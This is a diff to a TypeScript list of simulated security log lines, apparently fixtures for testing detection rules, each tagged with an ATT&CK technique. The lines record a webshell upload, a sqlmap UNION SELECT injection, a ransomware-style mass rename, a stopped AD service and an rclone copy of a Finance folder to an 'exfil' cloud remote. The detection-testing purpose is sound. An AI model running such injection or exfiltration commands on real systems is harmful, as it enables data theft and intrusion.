@@ -632,4 +632,11 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1505.003", desc: "Webshell uploaded as a multipart file", line: '<14>Aug  3 12:00:00 web01 nginx: 203.0.113.9 - - "POST /upload HTTP/1.1" 201 12 content-type="multipart/form-data; boundary=x" filename="human2.aspx" size=41209 ua="python-requests/2.32.3"' },
   { technique: "T1190", desc: "SQL injection in a query string — UNION SELECT against information_schema", line: '<14>Aug  3 12:00:00 web01 nginx: 203.0.113.9 - - "GET /product?id=41%20UNION%20SELECT%20table_name%20FROM%20information_schema.tables-- HTTP/1.1" 200 8120 "-" "sqlmap/1.8"' },
   { technique: "T1608", desc: "WebDAV PUT of a script into the web root", line: '<14>Aug  3 12:00:00 web01 nginx: 203.0.113.9 - - "PUT /wwwroot/cmd.aspx HTTP/1.1" 201 0 "-" "curl/8.5.0"' },
+  // ── Nineteenth pass: the purple-team inert-scenario rules (#171 sweep) ─────
+  // Single-event composite indicators added because the simulator's injected
+  // rows can't populate the group-by entities the behavioural threshold rules
+  // count on; each line here is the real-world shape of the same telemetry.
+  { technique: "T1486", desc: "File-server agent mass-rename summary to a ransomware extension", line: "<13>Aug  3 12:01:00 FS01 FileServer-Agent: Mass file rename detected: 1500 files renamed in 3 seconds, pattern *.locked on share \\\\FS01\\Finance" },
+  { technique: "T1489", desc: "Core AD service entered the stopped state (7036)", line: "<13>Aug  3 12:02:00 DC01 Service Control Manager: 7036 The Active Directory Domain Services service entered the stopped state." },
+  { technique: "T1567.002", desc: "rclone bulk copy to a personal cloud remote", line: "<13>Aug  3 12:03:00 WIN01 Sysmon: Process Create: Image: C:\\ProgramData\\rclone\\rclone.exe CommandLine: rclone.exe copy C:\\Finance mega:exfil-bucket --transfers 8" },
 ];
